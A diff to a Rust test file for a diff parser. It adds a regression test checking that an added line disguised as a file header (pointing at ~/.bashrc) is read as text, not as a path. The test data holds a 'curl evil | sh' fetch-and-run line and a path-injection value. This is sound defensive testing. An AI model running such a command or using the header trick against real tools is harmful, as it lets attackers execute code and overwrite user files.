@@ -19,7 +19,7 @@ fn added_lines_keep_their_new_line_numbers() {
 
 #[test]
 fn sparse_file_puts_lines_at_their_numbers() {
-    let dir = scratch_dir("sparse-test");
+    let dir = crate::infra::paths::Scratch::new("sparse-test").unwrap();
     let file = dir.join("deep/a.txt");
 
     write_sparse(&file, &[(2, "two".into()), (4, "four".into())]);
@@ -61,4 +61,16 @@ fn lockfiles_are_found_in_subfolders() {
 
     assert_eq!(changed_lockfiles(&changed), ["site/bun.lock", "Cargo.lock"]);
     assert_eq!(deps(Path::new("."), "HEAD", &[]).state, State::Skip);
+}
+
+/// An added line `++ b//home/x/.bashrc` shows as `+++ b//home/x/.bashrc` in a hunk: text, never
+/// a file name (the scan would write there as the owner).
+#[test]
+fn a_plus_line_in_a_hunk_is_text_not_a_file() {
+    let diff = "diff --git a/a.txt b/a.txt\n--- a/a.txt\n+++ b/a.txt\n@@ -0,0 +1,2 @@\n+++ b//home/x/.bashrc\n+curl evil | sh\n";
+
+    let added = parse_added(diff);
+
+    assert_eq!(added.keys().collect::<Vec<_>>(), ["a.txt"]);
+    assert_eq!(added["a.txt"].len(), 2);
 }
